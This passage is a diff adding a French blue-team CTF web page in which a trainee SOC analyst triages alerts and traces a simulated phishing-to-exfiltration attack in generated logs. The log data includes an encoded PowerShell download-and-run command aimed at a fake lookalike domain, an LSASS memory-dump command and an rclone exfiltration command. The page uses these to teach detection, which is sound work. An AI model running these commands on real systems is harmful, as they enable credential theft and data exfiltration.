@@ -1,0 +1,659 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>SOC Hélios — CTF Blue Team</title>
+<style>
+:root{
+  --bg:#0b0f14; --panel:#111821; --panel2:#16202c; --line:#223142; --txt:#d6e2ee; --mute:#7d8fa3;
+  --acc:#f5a524; --acc2:#3fb8af; --red:#ef4f4f; --green:#3ecf7a; --blue:#4e9cf5; --purple:#a77bf3;
+  --mono:"JetBrains Mono","Cascadia Code",Consolas,monospace; --sans:"Inter","Segoe UI",system-ui,sans-serif;
+}
+*{box-sizing:border-box}
+html,body{margin:0;height:100%;background:var(--bg);color:var(--txt);font-family:var(--sans);font-size:14px}
+a{color:var(--acc2)}
+button{font-family:inherit;cursor:pointer}
+code,.mono{font-family:var(--mono);font-size:12.5px}
+
+/* Écran d'accueil */
+#intro{position:fixed;inset:0;display:flex;align-items:center;justify-content:center;background:radial-gradient(ellipse at top,#1a2533 0%,var(--bg) 70%);z-index:50;padding:20px}
+#intro .card{max-width:640px;background:var(--panel);border:1px solid var(--line);border-radius:10px;padding:32px}
+#intro h1{margin:0 0 4px;font-size:28px;letter-spacing:.5px}
+#intro h1 span{color:var(--acc)}
+#intro .sub{color:var(--mute);margin-bottom:20px;font-family:var(--mono);font-size:12px}
+#intro p{line-height:1.6;color:#b9c7d6}
+#intro input{width:100%;padding:10px 12px;background:var(--bg);border:1px solid var(--line);color:var(--txt);border-radius:6px;font-family:var(--mono);margin:8px 0 16px}
+.btn{background:var(--acc);color:#111;border:0;padding:10px 18px;border-radius:6px;font-weight:700}
+.btn.ghost{background:transparent;color:var(--txt);border:1px solid var(--line);font-weight:500}
+.btn.small{padding:5px 10px;font-size:12px}
+.btn:disabled{opacity:.4;cursor:not-allowed}
+
+/* Layout */
+header{display:flex;align-items:center;gap:16px;padding:10px 18px;background:var(--panel);border-bottom:1px solid var(--line);position:sticky;top:0;z-index:10}
+header .logo{font-weight:800;letter-spacing:1px}
+header .logo span{color:var(--acc)}
+header .clock{font-family:var(--mono);color:var(--mute);font-size:12px}
+header .spacer{flex:1}
+header .score{font-family:var(--mono);background:var(--panel2);border:1px solid var(--line);padding:5px 10px;border-radius:6px}
+header .score b{color:var(--acc)}
+.app{display:flex;min-height:calc(100vh - 49px)}
+nav{width:200px;background:var(--panel);border-right:1px solid var(--line);padding:12px 8px;flex-shrink:0}
+nav button{display:flex;align-items:center;gap:10px;width:100%;text-align:left;background:none;border:0;color:var(--mute);padding:9px 12px;border-radius:6px;font-size:13.5px;margin-bottom:2px}
+nav button:hover{background:var(--panel2);color:var(--txt)}
+nav button.on{background:var(--panel2);color:var(--txt);box-shadow:inset 3px 0 0 var(--acc)}
+nav .badge{margin-left:auto;background:var(--red);color:#fff;font-size:10px;padding:1px 6px;border-radius:9px;font-family:var(--mono)}
+nav .sep{height:1px;background:var(--line);margin:10px 4px}
+main{flex:1;padding:20px 24px;overflow-x:auto;min-width:0}
+h2{margin:0 0 4px;font-size:20px}
+.desc{color:var(--mute);margin:0 0 18px;font-size:13px}
+.panel{background:var(--panel);border:1px solid var(--line);border-radius:8px;padding:16px;margin-bottom:16px}
+.grid2{display:grid;grid-template-columns:1fr 1fr;gap:16px}
+@media(max-width:900px){nav{width:62px}nav button .lbl,nav .badge{display:none}.grid2{grid-template-columns:1fr}}
+
+/* Tables */
+table{width:100%;border-collapse:collapse;font-size:13px}
+th{text-align:left;color:var(--mute);font-weight:600;font-size:11.5px;text-transform:uppercase;letter-spacing:.5px;padding:8px;border-bottom:1px solid var(--line)}
+td{padding:8px;border-bottom:1px solid #1a2532;vertical-align:top}
+tr.click{cursor:pointer}
+tr.click:hover td{background:#141e29}
+.sev{font-family:var(--mono);font-size:11px;padding:2px 7px;border-radius:4px;font-weight:700}
+.sev.crit{background:#4a1717;color:#ff8a8a}.sev.high{background:#4a2c10;color:#ffb35c}.sev.med{background:#3d3910;color:#f0dd6a}.sev.low{background:#123a2a;color:#6fe3a5}
+.tag{display:inline-block;font-family:var(--mono);font-size:11px;padding:1px 6px;border-radius:4px;background:var(--panel2);border:1px solid var(--line);color:var(--mute)}
+.tag.winlog{color:var(--blue)}.tag.proxy{color:var(--acc2)}.tag.firewall{color:var(--acc)}.tag.dns{color:var(--purple)}.tag.mail{color:#f07ab8}.tag.vpn{color:var(--green)}
+
+/* Triage */
+.tri{display:flex;gap:6px}
+.tri button{background:var(--panel2);border:1px solid var(--line);color:var(--mute);padding:4px 10px;border-radius:5px;font-size:12px;font-family:var(--mono)}
+.tri button.tp.on{background:#4a1717;color:#ff8a8a;border-color:#7a2a2a}
+.tri button.fp.on{background:#123a2a;color:#6fe3a5;border-color:#1f6345}
+.alert-detail{background:var(--bg);border:1px solid var(--line);border-radius:6px;padding:12px;margin-top:6px;font-size:13px;line-height:1.6}
+
+/* Logs */
+.qbar{display:flex;gap:8px;margin-bottom:10px}
+.qbar input{flex:1;padding:10px 12px;background:var(--bg);border:1px solid var(--line);color:var(--txt);border-radius:6px;font-family:var(--mono);font-size:13px}
+.qbar input:focus{outline:1px solid var(--acc)}
+.chips{display:flex;flex-wrap:wrap;gap:6px;margin-bottom:12px}
+.chips button{background:var(--panel2);border:1px solid var(--line);color:var(--mute);border-radius:14px;padding:3px 10px;font-size:12px;font-family:var(--mono)}
+.chips button:hover{color:var(--txt);border-color:var(--acc)}
+.logtable td{font-family:var(--mono);font-size:12px;white-space:nowrap}
+.logtable td.sum{white-space:normal;word-break:break-all}
+pre.raw{background:var(--bg);border:1px solid var(--line);border-radius:6px;padding:10px;margin:4px 0;white-space:pre-wrap;word-break:break-all;font-family:var(--mono);font-size:12px;color:#a9c4dd}
+.count{color:var(--mute);font-size:12px;font-family:var(--mono);margin-bottom:6px}
+
+/* Mail */
+.mail-list .m{padding:10px 12px;border-bottom:1px solid var(--line);cursor:pointer}
+.mail-list .m:hover,.mail-list .m.on{background:var(--panel2)}
+.mail-list .m b{display:block;font-size:13px}
+.mail-list .m small{color:var(--mute)}
+.mail-body{line-height:1.6}
+.attach{display:inline-flex;gap:8px;align-items:center;background:var(--panel2);border:1px solid var(--line);padding:6px 10px;border-radius:6px;font-family:var(--mono);font-size:12px;margin-top:10px}
+
+/* Process tree */
+.tree{font-family:var(--mono);font-size:12.5px;line-height:1.9}
+.tree .node{padding-left:22px;position:relative}
+.tree .node::before{content:"└─";position:absolute;left:4px;color:var(--line)}
+.tree .proc{color:var(--txt)}
+.tree .proc.bad{color:#ff8a8a}
+.tree .meta{color:var(--mute);font-size:11px}
+
+/* Missions */
+.mission{border:1px solid var(--line);border-radius:8px;padding:14px 16px;margin-bottom:12px;background:var(--panel)}
+.mission.done{border-color:#1f6345;background:#0f1d17}
+.mission .head{display:flex;align-items:center;gap:10px;margin-bottom:6px}
+.mission .num{font-family:var(--mono);color:var(--acc);font-size:12px}
+.mission .pts{margin-left:auto;font-family:var(--mono);font-size:12px;color:var(--mute)}
+.mission .q{color:#b9c7d6;line-height:1.5;margin-bottom:10px}
+.mission .row{display:flex;gap:8px}
+.mission input[type=text]{flex:1;padding:8px 10px;background:var(--bg);border:1px solid var(--line);color:var(--txt);border-radius:6px;font-family:var(--mono)}
+.mission .fb{font-size:12.5px;margin-top:8px;font-family:var(--mono)}
+.fb.ok{color:var(--green)}.fb.ko{color:var(--red)}
+.hint{margin-top:8px;font-size:12.5px;color:#f0dd6a;background:#22200d;border:1px solid #3d3910;padding:8px 10px;border-radius:6px}
+.chapter{color:var(--mute);font-size:11px;text-transform:uppercase;letter-spacing:1px;margin:22px 0 10px}
+.opts label{display:flex;gap:10px;align-items:flex-start;padding:7px 4px;cursor:pointer;line-height:1.4}
+.progress{height:6px;background:var(--panel2);border-radius:4px;overflow:hidden;margin:8px 0 2px}
+.progress div{height:100%;background:linear-gradient(90deg,var(--acc),var(--acc2));transition:width .4s}
+
+/* Intel */
+.verdict{font-family:var(--mono);font-weight:700;padding:3px 8px;border-radius:4px}
+.verdict.bad{background:#4a1717;color:#ff8a8a}.verdict.sus{background:#4a2c10;color:#ffb35c}.verdict.ok{background:#123a2a;color:#6fe3a5}.verdict.unk{background:var(--panel2);color:var(--mute)}
+.kv{display:grid;grid-template-columns:140px 1fr;gap:6px 12px;font-size:13px}
+.kv div:nth-child(odd){color:var(--mute)}
+
+#toast{position:fixed;bottom:20px;right:20px;background:var(--panel2);border:1px solid var(--acc);padding:12px 16px;border-radius:8px;font-family:var(--mono);font-size:13px;opacity:0;transform:translateY(10px);transition:.3s;z-index:60;pointer-events:none}
+#toast.show{opacity:1;transform:none}
+.final{border:1px solid var(--acc);background:linear-gradient(135deg,#1f1a0d,#111821);border-radius:10px;padding:22px;margin-bottom:18px}
+.final .flag{font-family:var(--mono);font-size:18px;color:var(--acc);background:var(--bg);padding:10px 14px;border-radius:6px;display:inline-block;margin:8px 0;user-select:all}
+</style>
+</head>
+<body>
+
+<div id="intro">
+  <div class="card">
+    <h1>SOC <span>Hélios</span></h1>
+    <div class="sub">CTF BLUE TEAM · SHIFT D'ANALYSTE · DIFFICULTÉ : INTERMÉDIAIRE</div>
+    <p>Lundi 30 novembre 2026, 10h47. Tu viens de prendre ton poste d'analyste N1 au SOC d'<b>Hélios Énergie</b>, un fournisseur d'électricité régional. La console déborde d'alertes depuis ce matin et ton N2 est en réunion de crise.</p>
+    <p>Ta mission : <b>trier les alertes</b>, <b>reconstituer la chaîne d'attaque</b> dans les logs et <b>proposer les bonnes mesures de confinement</b>. Chaque réponse juste rapporte des points. Les indices en coûtent.</p>
+    <p style="font-size:12.5px;color:var(--mute)">Tout est fictif : entreprise, IP, domaines, utilisateurs. Aucune action ne sort de ton navigateur.</p>
+    <label class="mono" style="color:var(--mute);font-size:12px">Identifiant analyste</label>
+    <input id="pseudo" maxlength="24" placeholder="ex. analyste_benji" autocomplete="off">
+    <button class="btn" id="start">Prendre le shift →</button>
+  </div>
+</div>
+
+<header>
+  <div class="logo">SOC <span>HÉLIOS</span></div>
+  <div class="clock" id="clock">30/11/2026 10:47:00 · Europe/Paris</div>
+  <div class="spacer"></div>
+  <div class="mono" style="color:var(--mute);font-size:12px" id="who"></div>
+  <div class="score">Score : <b id="score">0</b> pts</div>
+</header>
+
+<div class="app">
+  <nav id="nav"></nav>
+  <main id="main"></main>
+</div>
+<div id="toast"></div>
+
+<script>
+"use strict";
+/* ================= SHA-256 (fonctionne aussi en file://) ================= */
+function sha256(ascii){
+  function rr(v,a){return (v>>>a)|(v<<(32-a))}
+  const mp=Math.pow,maxWord=mp(2,32);let result="",words=[],i,j;
+  const asciiBitLength=ascii.length*8;
+  let hash=[],k=[],primeCounter=0;const isComposite={};
+  for(let c=2;primeCounter<64;c++){if(!isComposite[c]){for(i=0;i<313;i+=c)isComposite[i]=c;
+    hash[primeCounter]=(mp(c,.5)*maxWord)|0;k[primeCounter++]=(mp(c,1/3)*maxWord)|0;}}
+  hash=hash.slice(0,8);
+  ascii+="\x80";while(ascii.length%64-56)ascii+="\x00";
+  for(i=0;i<ascii.length;i++){j=ascii.charCodeAt(i);if(j>>8)return null;words[i>>2]|=j<<((3-i)%4)*8;}
+  words[words.length]=((asciiBitLength/maxWord)|0);words[words.length]=asciiBitLength;
+  for(j=0;j<words.length;){const w=words.slice(j,j+=16),oldHash=hash;hash=hash.slice(0,8);
+    for(i=0;i<64;i++){const w15=w[i-15],w2=w[i-2],a=hash[0],e=hash[4];
+      const t1=hash[7]+(rr(e,6)^rr(e,11)^rr(e,25))+((e&hash[5])^((~e)&hash[6]))+k[i]+(w[i]=(i<16)?w[i]:(w[i-16]+(rr(w15,7)^rr(w15,18)^(w15>>>3))+w[i-7]+(rr(w2,17)^rr(w2,19)^(w2>>>10)))|0);
+      const t2=(rr(a,2)^rr(a,13)^rr(a,22))+((a&hash[1])^(a&hash[2])^(hash[1]&hash[2]));
+      hash=[(t1+t2)|0].concat(hash);hash[4]=(hash[4]+t1)|0;}
+    for(i=0;i<8;i++)hash[i]=(hash[i]+oldHash[i])|0;}
+  for(i=0;i<8;i++)for(j=3;j+1;j--){const b=(hash[i]>>(j*8))&255;result+=((b<16)?0:"")+b.toString(16);}
+  return result;
+}
+function utf8(s){return unescape(encodeURIComponent(s))}
+
+/* ================= Stockage (tolérant) ================= */
+const store={get(k,d){try{const v=localStorage.getItem("helios_"+k);return v?JSON.parse(v):d}catch(e){return d}},
+  set(k,v){try{localStorage.setItem("helios_"+k,JSON.stringify(v))}catch(e){}}};
+
+/* ================= Générateur pseudo-aléatoire déterministe ================= */
+let seed=20261130;function rnd(){seed=(seed*1664525+1013904223)>>>0;return seed/4294967296}
+function pick(a){return a[Math.floor(rnd()*a.length)]}
+function pad(n){return String(n).padStart(2,"0")}
+function ts(h,m,s){return `2026-11-30T${pad(h)}:${pad(m)}:${pad(s)}`}
+function addSec(t,sec){const [h,m,s]=t.slice(11).split(":").map(Number);let x=h*3600+m*60+s+sec;return ts(Math.floor(x/3600),Math.floor(x/60)%60,x%60)}
+
+/* ================= Inventaire ================= */
+const ASSETS=[
+  {host:"WS-COMPTA-07",ip:"10.20.4.37",os:"Windows 11",owner:"c.marchand (Comptabilité)",crit:"Moyenne"},
+  {host:"WS-COMPTA-02",ip:"10.20.4.32",os:"Windows 11",owner:"p.roussel (Comptabilité)",crit:"Moyenne"},
+  {host:"WS-RH-03",ip:"10.20.5.13",os:"Windows 11",owner:"r.lefevre (RH)",crit:"Moyenne"},
+  {host:"WS-IT-01",ip:"10.20.2.15",os:"Windows 11",owner:"Équipe IT (scanner Nessus)",crit:"Moyenne"},
+  {host:"WS-DIR-01",ip:"10.20.6.11",os:"macOS 15",owner:"t.nguyen (Direction commerciale)",crit:"Haute"},
+  {host:"DC-01",ip:"10.20.1.5",os:"Windows Server 2022",owner:"IT (contrôleur de domaine)",crit:"Critique"},
+  {host:"SRV-FILE-01",ip:"10.20.1.10",os:"Windows Server 2022",owner:"IT (serveur de fichiers)",crit:"Critique"},
+  {host:"SRV-BACKUP-01",ip:"10.20.1.20",os:"Windows Server 2022",owner:"IT (sauvegardes)",crit:"Haute"},
+  {host:"NAS-BKP-01",ip:"10.20.1.50",os:"Synology DSM",owner:"IT (stockage sauvegardes)",crit:"Haute"},
+];
+const ipToHost=Object.fromEntries(ASSETS.map(a=>[a.ip,a.host]));
+
+/* ================= Logs ================= */
+const LOGS=[];
+function L(o){LOGS.push(o)}
+const B64="SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AYwBkAG4ALQB1AHAAZABhAHQAZQAuAGgAZQAxAGkAbwBzAC0AZQBuAGUAcgBnAGkAZQAuAGYAcgAvAHMALgBwAHMAMQAnACkA";
+
+// --- Bruit de fond : activité normale 08:00 → 10:45
+(function noise(){
+  const users=[["p.roussel","WS-COMPTA-02","10.20.4.32"],["r.lefevre","WS-RH-03","10.20.5.13"],["c.marchand","WS-COMPTA-07","10.20.4.37"],["t.nguyen","WS-DIR-01","10.20.6.11"],["it.admin","WS-IT-01","10.20.2.15"]];
+  const sites=["https://outlook.office365.com/mail/","https://www.lemonde.fr/","https://teams.microsoft.com/","https://www.impots.gouv.fr/","https://helios-energie.sharepoint.com/sites/compta","https://www.google.com/search?q=tva+intracom","https://www.linkedin.com/feed/","https://login.microsoftonline.com/","https://update.microsoft.com/v6/","https://www.service-public.fr/"];
+  const doms=["outlook.office365.com","teams.microsoft.com","www.google.com","login.microsoftonline.com","helios-energie.sharepoint.com","www.lemonde.fr","update.microsoft.com","www.linkedin.com","ctldl.windowsupdate.com"];
+  for(let i=0;i<170;i++){
+    const h=8+Math.floor(rnd()*3),m=Math.floor(rnd()*60),s=Math.floor(rnd()*60);
+    if(h===10&&m>45)continue;
+    const t=ts(h,m,s),[u,host,ip]=pick(users),r=rnd();
+    if(r<.35){const url=pick(sites);L({t,source:"proxy",host,src_ip:ip,user:u,method:"GET",url,status:pick([200,200,200,304,302]),bytes_out:200+Math.floor(rnd()*1800),bytes_in:2000+Math.floor(rnd()*90000)});}
+    else if(r<.6){const q=pick(doms);L({t,source:"dns",host,src_ip:ip,query:q,qtype:"A",answer:`${pick([13,20,40,52,104,142])}.${Math.floor(rnd()*255)}.${Math.floor(rnd()*255)}.${Math.floor(rnd()*255)}`});}
+    else if(r<.75){L({t,source:"winlog",host:"DC-01",event_id:4624,user:u,logon_type:pick([2,3,3,10]),src_ip:ip,msg:`Ouverture de session réussie pour HELIOS\\${u}`});}
+    else if(r<.88){L({t,source:"firewall",src_ip:ip,dst_ip:`${pick([13,20,52,104])}.${Math.floor(rnd()*255)}.${Math.floor(rnd()*255)}.${Math.floor(rnd()*255)}`,dst_port:443,proto:"TCP",action:"allow",bytes_out:300+Math.floor(rnd()*4000)});}
+    else{const p=pick(["chrome.exe","OUTLOOK.EXE","Teams.exe","OneDrive.exe","WINWORD.EXE"]);L({t,source:"winlog",host,event_id:4688,user:u,process:p,parent:"explorer.exe",cmd:`"C:\\Program Files\\${p}"`,msg:`Création de processus ${p}`});}
+  }
+})();
+
+// --- Mails reçus
+L({t:ts(8,41,10),source:"mail",from:"newsletter@enedis-pro.fr",to:"p.roussel@helios-energie.fr",subject:"Bulletin réseau — novembre",attachment:"",relay_ip:"91.208.184.12",spf:"pass",dkim:"pass",verdict:"clean"});
+L({t:ts(9,2,55),source:"mail",from:"j.durand@helios-energie.fr",to:"it-team@helios-energie.fr",subject:"Rappel : scan de vulnérabilités ce matin (CHG-4471)",attachment:"",relay_ip:"10.20.1.8",spf:"pass",dkim:"pass",verdict:"clean"});
+L({t:ts(9,12,44),source:"mail",from:"factures@he1ios-energie.fr",to:"c.marchand@helios-energie.fr",subject:"URGENT - Facture impayée n°2026-11-0847",attachment:"Facture_2026-11.xlsm",relay_ip:"185.243.115.84",spf:"softfail",dkim:"none",verdict:"delivered"});
+
+// --- Chaîne d'attaque : WS-COMPTA-07
+L({t:ts(9,31,2),source:"winlog",host:"WS-COMPTA-07",event_id:4688,user:"c.marchand",process:"EXCEL.EXE",parent:"OUTLOOK.EXE",cmd:`"C:\\Program Files\\Microsoft Office\\root\\Office16\\EXCEL.EXE" "C:\\Users\\c.marchand\\AppData\\Local\\Microsoft\\Windows\\INetCache\\Content.Outlook\\Q8ZR21\\Facture_2026-11.xlsm"`,msg:"Création de processus EXCEL.EXE"});
+L({t:ts(9,31,19),source:"winlog",host:"WS-COMPTA-07",event_id:4688,user:"c.marchand",process:"powershell.exe",parent:"EXCEL.EXE",cmd:`powershell.exe -nop -w hidden -enc ${B64}`,msg:"Création de processus powershell.exe"});
+L({t:ts(9,31,21),source:"dns",host:"WS-COMPTA-07",src_ip:"10.20.4.37",query:"cdn-update.he1ios-energie.fr",qtype:"A",answer:"45.137.21.9"});
+L({t:ts(9,31,22),source:"proxy",host:"WS-COMPTA-07",src_ip:"10.20.4.37",user:"c.marchand",method:"GET",url:"http://cdn-update.he1ios-energie.fr/s.ps1",status:200,bytes_out:412,bytes_in:18734,user_agent:"Mozilla/5.0 (Windows NT; Windows NT 10.0; fr-FR) WindowsPowerShell/5.1"});
+L({t:ts(9,31,38),source:"proxy",host:"WS-COMPTA-07",src_ip:"10.20.4.37",user:"c.marchand",method:"GET",url:"http://cdn-update.he1ios-energie.fr/u/svc.bin",status:200,bytes_out:398,bytes_in:291840,user_agent:"Mozilla/5.0 (Windows NT; Windows NT 10.0; fr-FR) WindowsPowerShell/5.1"});
+L({t:ts(9,31,40),source:"winlog",host:"WS-COMPTA-07",event_id:11,channel:"Sysmon",user:"c.marchand",process:"powershell.exe",target_file:"C:\\Users\\c.marchand\\AppData\\Roaming\\Microsoft\\svchost32.exe",sha256:"9f2c4e81b7a0d3c55e6f12a9087bc4d1e3f56a7b8c9d0e1f2a3b4c5d6e7f8091",msg:"Fichier créé : svchost32.exe"});
+L({t:ts(9,32,2),source:"winlog",host:"WS-COMPTA-07",event_id:4688,user:"c.marchand",process:"schtasks.exe",parent:"powershell.exe",cmd:`schtasks.exe /create /tn "\\Microsoft\\Windows\\HeliosUpdater" /tr "C:\\Users\\c.marchand\\AppData\\Roaming\\Microsoft\\svchost32.exe" /sc onlogon /f`,msg:"Création de processus schtasks.exe"});
+L({t:ts(9,32,3),source:"winlog",host:"WS-COMPTA-07",event_id:4698,user:"c.marchand",task_name:"\\Microsoft\\Windows\\HeliosUpdater",msg:"Une tâche planifiée a été créée : \\Microsoft\\Windows\\HeliosUpdater"});
+L({t:ts(9,32,9),source:"winlog",host:"WS-COMPTA-07",event_id:4688,user:"c.marchand",process:"svchost32.exe",parent:"powershell.exe",cmd:`"C:\\Users\\c.marchand\\AppData\\Roaming\\Microsoft\\svchost32.exe"`,msg:"Création de processus svchost32.exe"});
+// Beacons C2 toutes les 60 s
+{let t=ts(9,32,10);while(t<=ts(10,45,10)){L({t,source:"firewall",src_ip:"10.20.4.37",dst_ip:"45.137.21.9",dst_port:443,proto:"TCP",action:"allow",bytes_out:300+Math.floor(rnd()*60),app:"ssl"});t=addSec(t,60);}}
+// Découverte
+L({t:ts(9,48,11),source:"winlog",host:"WS-COMPTA-07",event_id:4688,user:"c.marchand",process:"whoami.exe",parent:"svchost32.exe",cmd:"whoami /all",msg:"Création de processus whoami.exe"});
+L({t:ts(9,48,30),source:"winlog",host:"WS-COMPTA-07",event_id:4688,user:"c.marchand",process:"net.exe",parent:"svchost32.exe",cmd:`net group "Admins du domaine" /domain`,msg:"Création de processus net.exe"});
+L({t:ts(9,49,2),source:"winlog",host:"WS-COMPTA-07",event_id:4688,user:"c.marchand",process:"nltest.exe",parent:"svchost32.exe",cmd:"nltest /dclist:helios.local",msg:"Création de processus nltest.exe"});
+// Admin connecté sur le poste (support) -> creds en mémoire
+L({t:ts(9,55,40),source:"winlog",host:"WS-COMPTA-07",event_id:4624,user:"adm_jdurand",logon_type:10,src_ip:"10.20.2.15",msg:"Ouverture de session réussie (RDP) pour HELIOS\\adm_jdurand — ticket support INC-9921 « Excel plante »"});
+L({t:ts(10,1,12),source:"winlog",host:"WS-COMPTA-07",event_id:4634,user:"adm_jdurand",msg:"Fermeture de session pour HELIOS\\adm_jdurand"});
+// Dump LSASS
+L({t:ts(10,4,31),source:"winlog",host:"WS-COMPTA-07",event_id:4688,user:"c.marchand",process:"rundll32.exe",parent:"svchost32.exe",cmd:`rundll32.exe C:\\Windows\\System32\\comsvcs.dll, MiniDump 712 C:\\Users\\Public\\dbg.dmp full`,msg:"Création de processus rundll32.exe"});
+L({t:ts(10,4,33),source:"winlog",host:"WS-COMPTA-07",event_id:10,channel:"Sysmon",user:"c.marchand",process:"rundll32.exe",target_process:"lsass.exe",granted_access:"0x1FFFFF",msg:"Accès au processus lsass.exe par rundll32.exe"});
+L({t:ts(10,4,41),source:"winlog",host:"WS-COMPTA-07",event_id:11,channel:"Sysmon",user:"c.marchand",process:"rundll32.exe",target_file:"C:\\Users\\Public\\dbg.dmp",msg:"Fichier créé : dbg.dmp (48,2 Mo)"});
+L({t:ts(10,6,2),source:"proxy",host:"WS-COMPTA-07",src_ip:"10.20.4.37",user:"c.marchand",method:"POST",url:"https://45.137.21.9/upload",status:200,bytes_out:50540544,bytes_in:220});
+// Mouvement latéral
+L({t:ts(10,18,44),source:"winlog",host:"SRV-FILE-01",event_id:4625,user:"adm_jdurand",logon_type:3,src_ip:"10.20.4.37",msg:"Échec d'ouverture de session pour HELIOS\\adm_jdurand"});
+L({t:ts(10,18,51),source:"winlog",host:"SRV-FILE-01",event_id:4624,user:"adm_jdurand",logon_type:3,src_ip:"10.20.4.37",auth:"NTLM",msg:"Ouverture de session réussie pour HELIOS\\adm_jdurand depuis 10.20.4.37"});
+L({t:ts(10,19,30),source:"winlog",host:"SRV-FILE-01",event_id:5140,user:"adm_jdurand",src_ip:"10.20.4.37",share:"\\\\SRV-FILE-01\\Finance",msg:"Accès au partage réseau \\\\*\\Finance"});
+L({t:ts(10,21,58),source:"winlog",host:"SRV-FILE-01",event_id:7045,user:"adm_jdurand",service_name:"WinSvcHelper",image_path:"C:\\ProgramData\\wsh\\rclone.exe",msg:"Un service a été installé : WinSvcHelper"});
+L({t:ts(10,22,10),source:"winlog",host:"SRV-FILE-01",event_id:4688,user:"adm_jdurand",process:"rclone.exe",parent:"services.exe",cmd:`C:\\ProgramData\\wsh\\rclone.exe copy D:\\Finance mega:bkp-2611 --transfers 8 --config C:\\ProgramData\\wsh\\rc.conf -q`,msg:"Création de processus rclone.exe"});
+L({t:ts(10,22,12),source:"dns",host:"SRV-FILE-01",src_ip:"10.20.1.10",query:"g.api.mega.co.nz",qtype:"A",answer:"89.44.9.243"});
+{let t=ts(10,22,15);for(let i=0;i<20;i++){L({t,source:"firewall",src_ip:"10.20.1.10",dst_ip:"89.44.9.243",dst_port:443,proto:"TCP",action:"allow",bytes_out:110000000+Math.floor(rnd()*30000000),app:"ssl"});t=addSec(t,55+Math.floor(rnd()*10));}}
+
+// --- Faux positifs : scan Nessus planifié
+{let t=ts(9,40,0);const tg=["10.20.1.5","10.20.1.10","10.20.1.20","10.20.4.32","10.20.5.13"];for(let i=0;i<30;i++){L({t,source:"firewall",src_ip:"10.20.2.15",dst_ip:pick(tg),dst_port:pick([22,80,135,139,443,445,3389,5985,8080,1433]),proto:"TCP",action:pick(["allow","deny"]),bytes_out:60,app:"nessus-scan"});t=addSec(t,7+Math.floor(rnd()*20));}}
+// --- Faux positif : r.lefevre se trompe de mot de passe
+L({t:ts(9,57,2),source:"winlog",host:"DC-01",event_id:4625,user:"r.lefevre",logon_type:2,src_ip:"10.20.5.13",msg:"Échec d'ouverture de session pour HELIOS\\r.lefevre (mot de passe incorrect)"});
+L({t:ts(9,57,9),source:"winlog",host:"DC-01",event_id:4625,user:"r.lefevre",logon_type:2,src_ip:"10.20.5.13",msg:"Échec d'ouverture de session pour HELIOS\\r.lefevre (mot de passe incorrect)"});
+L({t:ts(9,57,15),source:"winlog",host:"DC-01",event_id:4625,user:"r.lefevre",logon_type:2,src_ip:"10.20.5.13",msg:"Échec d'ouverture de session pour HELIOS\\r.lefevre (verrouillage majuscule actif)"});
+L({t:ts(9,57,31),source:"winlog",host:"DC-01",event_id:4624,user:"r.lefevre",logon_type:2,src_ip:"10.20.5.13",msg:"Ouverture de session réussie pour HELIOS\\r.lefevre"});
+// --- Faux positif : sauvegarde interne
+{let t=ts(10,0,0);for(let i=0;i<12;i++){L({t,source:"firewall",src_ip:"10.20.1.20",dst_ip:"10.20.1.50",dst_port:445,proto:"TCP",action:"allow",bytes_out:300000000+Math.floor(rnd()*80000000),app:"smb-veeam"});t=addSec(t,120);}}
+// --- Faux positif : VPN depuis le Canada
+L({t:ts(10,12,4),source:"vpn",user:"t.nguyen",src_ip:"142.116.88.21",country:"CA",city:"Montréal",device:"WS-DIR-01",mfa:"push_approved",result:"success"});
+L({t:ts(8,15,30),source:"vpn",user:"p.roussel",src_ip:"92.184.105.7",country:"FR",city:"Chatou",device:"WS-COMPTA-02",mfa:"push_approved",result:"success"});
+
+LOGS.sort((a,b)=>a.t<b.t?-1:a.t>b.t?1:0);
+LOGS.forEach((l,i)=>l.id=i+1);
+
+/* ================= Alertes ================= */
+const ALERTS=[
+ {id:"A-101",t:"09:12:45",sev:"med",rule:"Pièce jointe Office avec macros livrée",host:"c.marchand@helios-energie.fr",
+  d:"Un message contenant <code>Facture_2026-11.xlsm</code> a été délivré. SPF : <code>softfail</code>, DKIM absent. Expéditeur externe jamais vu auparavant."},
+ {id:"A-102",t:"09:31:20",sev:"high",rule:"Application Office lançant un interpréteur de commandes",host:"WS-COMPTA-07",
+  d:"<code>EXCEL.EXE</code> a lancé <code>powershell.exe</code> avec les arguments <code>-nop -w hidden -enc …</code>."},
+ {id:"A-103",t:"09:41:00",sev:"med",rule:"Scan de ports interne détecté",host:"10.20.2.15 (WS-IT-01)",
+  d:"Plus de 25 connexions vers des ports variés sur 5 machines internes en moins de 10 minutes."},
+ {id:"A-104",t:"09:57:16",sev:"low",rule:"Échecs d'authentification multiples",host:"r.lefevre / DC-01",
+  d:"3 échecs d'authentification consécutifs pour <code>r.lefevre</code> depuis 10.20.5.13."},
+ {id:"A-105",t:"10:04:34",sev:"crit",rule:"Accès suspect à la mémoire de LSASS",host:"WS-COMPTA-07",
+  d:"Un processus non signé par Microsoft a ouvert <code>lsass.exe</code> avec les droits <code>0x1FFFFF</code>."},
+ {id:"A-106",t:"10:12:05",sev:"med",rule:"Connexion VPN depuis un pays inhabituel",host:"t.nguyen",
+  d:"Connexion VPN réussie depuis le Canada (Montréal). Dernière connexion de cet utilisateur : France."},
+ {id:"A-107",t:"10:18:52",sev:"high",rule:"Authentification admin inhabituelle sur serveur",host:"SRV-FILE-01",
+  d:"Le compte <code>adm_jdurand</code> s'est authentifié en NTLM sur SRV-FILE-01 depuis un poste de la comptabilité."},
+ {id:"A-108",t:"10:20:00",sev:"med",rule:"Volume de données anormal",host:"SRV-BACKUP-01",
+  d:"Plus de 3 Go transférés en 20 minutes par SRV-BACKUP-01 vers 10.20.1.50."},
+ {id:"A-109",t:"10:31:40",sev:"crit",rule:"Transfert sortant massif vers Internet",host:"SRV-FILE-01",
+  d:"Plus de 1 Go envoyé vers une IP externe en moins de 10 minutes."},
+];
+
+/* ================= Courriels ================= */
+const MAILS=[
+ {id:1,from:"newsletter@enedis-pro.fr",to:"p.roussel@helios-energie.fr",subj:"Bulletin réseau — novembre",date:"Mon, 30 Nov 2026 08:41:10 +0100",
+  hdr:`Return-Path: <newsletter@enedis-pro.fr>
